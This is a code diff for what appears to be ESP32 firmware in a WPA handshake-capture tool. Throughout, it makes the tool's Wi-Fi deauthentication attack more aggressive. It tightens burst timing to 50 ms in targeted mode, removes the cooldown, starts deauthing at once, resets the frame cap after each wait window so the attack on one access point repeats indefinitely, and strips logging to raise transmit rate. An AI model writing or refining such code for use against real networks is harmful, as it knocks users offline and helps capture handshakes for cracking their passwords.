@@ -10,8 +10,9 @@
 
 namespace {
 constexpr uint32_t CHANNEL_HOLD_MS = 300;      // RECON dwell per channel
-constexpr uint32_t DEAUTH_BURST_GAP_MS = 150;  // gap between deauth frames
-constexpr uint32_t DEAUTH_COOLDOWN_MS = 4000;  // min gap between bursts at one target
+constexpr uint32_t DEAUTH_BURST_GAP_MS = 150;  // hopping: gap between bursts
+constexpr uint32_t DEAUTH_BURST_GAP_LOCKED_MS = 50;  // locked: denser kick
+constexpr uint32_t DEAUTH_COOLDOWN_MS = 4000;  // hopping only: don't re-pick same AP immediately
 // Clients often take several seconds to notice the kick and reauth; 2.5s
 // was too short and caused WAIT timeouts before M1/M2 arrived.
 constexpr uint32_t WAIT_WINDOW_MS = 10000;
@@ -219,6 +220,7 @@ void HandshakeSniffer::begin(PcapStore::Backend backend) {
 
   backend_ = backend;
   locked_ = false;
+  deauthEnabled_ = true;
   memset(lockedBssid_, 0, sizeof(lockedBssid_));
   clearDeauthDest();
   phase_ = RECON;
@@ -256,13 +258,13 @@ void HandshakeSniffer::beginTargeted(PcapStore::Backend backend,
 
   backend_ = backend;
   locked_ = true;
+  deauthEnabled_ = true;
   memcpy(lockedBssid_, bssid, 6);
   if (staMac) {
     setDeauthDest(staMac);
   } else {
     clearDeauthDest();
   }
-  phase_ = RECON;
   channel_ = channel < MIN_CHANNEL
                  ? MIN_CHANNEL
                  : (channel > MAX_CHANNEL ? MAX_CHANNEL : channel);
@@ -283,6 +285,8 @@ void HandshakeSniffer::beginTargeted(PcapStore::Backend backend,
   t.rssi = rssi;
   t.lastSeenMs = millis();
   targetCount_ = 1;
+  activeTarget_ = 0;
+  phase_ = INTERACT;
 
   g_active = this;
   Net::parkRadio();
@@ -296,10 +300,10 @@ void HandshakeSniffer::beginTargeted(PcapStore::Backend backend,
   esp_wifi_set_promiscuous(true);
   esp_wifi_set_channel(channel_, WIFI_SECOND_CHAN_NONE);
   if (deauthDestSet_) {
-    note("TARGET '%s' CH%02d STA %02X:%02X:..", t.ssid, channel_,
+    note("INTERACT '%s' CH%02d STA %02X:%02X:..", t.ssid, channel_,
          deauthDest_[0], deauthDest_[1]);
   } else {
-    note("TARGET '%s' CH%02d", t.ssid, channel_);
+    note("INTERACT '%s' CH%02d", t.ssid, channel_);
   }
 }
 
@@ -333,13 +337,17 @@ void HandshakeSniffer::hop() {
 
 void HandshakeSniffer::pickTarget() {
   if (!deauthEnabled_) return;
+  const int cap = locked_ ? MAX_DEAUTHS_LOCKED : MAX_DEAUTHS_PER_TARGET;
   for (int i = 0; i < targetCount_; i++) {
     Target &t = targets_[i];
     if (locked_ && memcmp(t.bssid, lockedBssid_, 6) != 0) continue;
     if (t.handshakeCaptured) continue;
     if (t.channel != channel_) continue;
-    if (t.deauthsSent >= MAX_DEAUTHS_PER_TARGET) continue;
-    if (t.lastDeauthMs != 0 && millis() - t.lastDeauthMs < DEAUTH_COOLDOWN_MS)
+    if (t.deauthsSent >= cap) continue;
+    // Hopping only: don't hammer the same AP the moment WAIT/RECON returns.
+    // Locked mode already spent WAIT_WINDOW_MS listening; skip this.
+    if (!locked_ && t.lastDeauthMs != 0 &&
+        millis() - t.lastDeauthMs < DEAUTH_COOLDOWN_MS)
       continue;
     activeTarget_ = i;
     phase_ = INTERACT;
@@ -364,21 +372,16 @@ void HandshakeSniffer::sendDeauth(Target &t) {
   uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
   if (!dest) dest = broadcast;
 
-  // One attempt = bidirectional burst; counts as a single step toward
-  // MAX_DEAUTHS_PER_TARGET so the session cap stays meaningful.
+  // One successful burst = one step toward the per-target cap. TX display
+  // counts actual frames (same units as DeauthFlood). Do not Serial-log
+  // every burst: USB-CDC printf on the UI task stalls tick() and was why
+  // locked-mode TX crawled.
   uint32_t sent = RawTx::txBidirectionalBurst(t.bssid, dest);
-  if (deauthDestSet_) {
-    note("deauth bi #%d '%s' STA", t.deauthsSent + 1,
-         t.ssid[0] ? t.ssid : "?");
-  } else {
-    note("deauth bi #%d '%s' CH%02d", t.deauthsSent + 1,
-         t.ssid[0] ? t.ssid : "?", channel_);
-  }
-  (void)sent;
+  deauthsSentTotal_ += sent;
+  if (sent == 0) return;
 
   t.deauthsSent++;
   t.lastDeauthMs = millis();
-  deauthsSentTotal_++;
 }
 
 void HandshakeSniffer::setDeauthDest(const uint8_t *staMac) {
@@ -398,10 +401,16 @@ void HandshakeSniffer::clearDeauthDest() {
 void HandshakeSniffer::setDeauthEnabled(bool on) {
   if (deauthEnabled_ == on) return;
   deauthEnabled_ = on;
-  // Drop out of an in-flight INTERACT/WAIT so passive mode is immediate.
   if (!on && (phase_ == INTERACT || phase_ == WAIT)) {
     activeTarget_ = -1;
     phase_ = RECON;
+  }
+  if (on && locked_ && targetCount_ > 0 && !targets_[0].handshakeCaptured) {
+    targets_[0].deauthsSent = 0;
+    targets_[0].lastDeauthMs = 0;
+    activeTarget_ = 0;
+    phase_ = INTERACT;
+    phaseStartMs_ = millis();
   }
   note(on ? "deauth ON" : "PASSIVE sniff");
 }
@@ -423,14 +432,19 @@ void HandshakeSniffer::tick() {
 
     case INTERACT: {
       Target &t = targets_[activeTarget_];
-      if (t.deauthsSent >= MAX_DEAUTHS_PER_TARGET) {
+      const int cap = locked_ ? MAX_DEAUTHS_LOCKED : MAX_DEAUTHS_PER_TARGET;
+      if (t.deauthsSent >= cap) {
         phase_ = WAIT;
         phaseStartMs_ = millis();
         note("WAIT EAPOL '%s' %ds", t.ssid[0] ? t.ssid : "?",
              (int)(WAIT_WINDOW_MS / 1000));
         break;
       }
-      if (millis() - t.lastDeauthMs >= DEAUTH_BURST_GAP_MS) sendDeauth(t);
+      const uint32_t gap =
+          locked_ ? DEAUTH_BURST_GAP_LOCKED_MS : DEAUTH_BURST_GAP_MS;
+      if (t.lastDeauthMs == 0 || millis() - t.lastDeauthMs >= gap) {
+        sendDeauth(t);
+      }
       break;
     }
 
@@ -440,11 +454,14 @@ void HandshakeSniffer::tick() {
         if (!t.handshakeCaptured) {
           note("WAIT timeout '%s' m=0x%02X", t.ssid[0] ? t.ssid : "?",
                t.eapolSeenMask);
-          // Locked (targeted) mode: reset the deauth cap so we keep
-          // hunting the same AP after the linger window.
+          // Locked (targeted) mode: reset the deauth cap and go straight
+          // back to INTERACT. Hopping returns to RECON (cooldown applies).
           if (locked_) {
             t.deauthsSent = 0;
-            t.lastDeauthMs = millis();
+            t.lastDeauthMs = 0;
+            phase_ = INTERACT;
+            phaseStartMs_ = millis();
+            break;
           }
         }
         activeTarget_ = -1;
